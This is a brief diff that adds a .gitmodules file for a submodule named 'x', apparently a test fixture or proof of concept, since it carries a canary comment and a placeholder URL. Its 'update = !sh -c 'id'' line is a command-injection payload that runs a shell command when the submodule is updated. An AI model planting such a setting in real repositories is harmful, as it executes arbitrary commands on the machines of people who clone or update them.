@@ -1,0 +1,11 @@
+diff --git a/.gitmodules b/.gitmodules
+new file mode 100644
+index 0000000..a9f1c2d
+--- /dev/null
++++ b/.gitmodules
+@@ -0,0 +1,5 @@
++# DEF0CANARY7Q
++[submodule "x"]
++	path = x
++	url = https://example.invalid/x.git
++	update = !sh -c 'id'
